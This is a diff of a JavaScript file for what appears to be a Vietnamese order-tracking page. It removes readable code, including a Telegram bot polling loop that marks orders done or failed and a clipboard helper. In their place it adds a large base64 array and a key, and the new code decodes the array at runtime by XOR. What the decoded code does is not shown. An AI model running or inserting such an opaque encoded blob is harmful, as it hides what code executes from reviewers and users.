+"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",
+"HRJNCU9nfFs="
+];
+  var _BRUjhfz="0cQcsULC6jtIwCBlpfhq9zgNGQEEcoXF";
+  var _Czsbtzg=atob(_fGfLfnh.join(""));
+  var _VWgLKgI=new Uint8Array(_Czsbtzg.length);
+  for(var _DunvBUN=0;_DunvBUN<_Czsbtzg.length;_DunvBUN++){
+    _VWgLKgI[_DunvBUN]=_Czsbtzg.charCodeAt(_DunvBUN)^_BRUjhfz.charCodeAt(_DunvBUN%_BRUjhfz.length);
   }
-}
-
-async function copyText(txt,successMsg){
-  const m=$('#copymsg');
-  try{await navigator.clipboard.writeText(txt);}
-  catch(e){const a=document.createElement('textarea');a.value=txt;document.body.appendChild(a);a.select();try{document.execCommand('copy');}catch(_){}a.remove();}
-  if(m){m.className='msg ok';m.textContent=successMsg;}
-}
-
-/* Lắng nghe lệnh /done và /notdone từ Telegram */
-let tgOffset = Number(localStorage.getItem('tbc_tg_offset') || 0);
-async function pollTelegram(){
-  try{
-    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/getUpdates?offset=${tgOffset}&timeout=0`);
-    const data = await res.json();
-    if(data.ok && Array.isArray(data.result) && data.result.length){
-      const hist = getHist();
-      let changed = false;
-
-      for(const u of data.result){
-        tgOffset = u.update_id + 1;
-        localStorage.setItem('tbc_tg_offset', String(tgOffset));
-
-        const msg = u.message || u.edited_message;
-        if(!msg || !msg.text) continue;
-        if(String(msg.chat.id) !== String(TG_CHAT_ID)) continue;
-
-        const txt = msg.text.trim();
-        const mDone = txt.match(/^\/done(?:@\w+)?(?:\s+([A-Za-z0-9_-]+))?$/i);
-        const mNot = txt.match(/^\/notdone(?:@\w+)?\s+([A-Za-z0-9_-]+)$/i);
-
-        if(mDone){
-          const targetId = mDone[1] ? mDone[1].toUpperCase() : null;
-          const target = targetId
-            ? hist.find(x => x.id.toUpperCase() === targetId)
-            : hist.find(x => x.status === 'pending');
-          if(target && target.status !== 'done'){
-            target.status = 'done';
-            changed = true;
-          }
-        } else if(mNot){
-          const targetId = mNot[1].toUpperCase();
-          const target = hist.find(x => x.id.toUpperCase() === targetId);
-          if(target && target.status !== 'failed'){
-            target.status = 'failed';
-            changed = true;
-          }
-        }
-      }
-
-      if(changed){
-        saveHist(hist);
-        if($('#v-history').classList.contains('on')) renderHistory();
-        if($('#v-done').classList.contains('on') && activeOrderId){
-          const cur = hist.find(x => x.id === activeOrderId);
-          if(cur) renderDoneView(cur);
-        }
-        if($('#modal').classList.contains('on') && currentModalId){
-          openOrderModal(currentModalId);
-        }
-      }
-    }
-  }catch(e){}
-  setTimeout(pollTelegram, 2500);
-}
-pollTelegram();
-
-/* Lịch sử */
-function statusBadge(st){
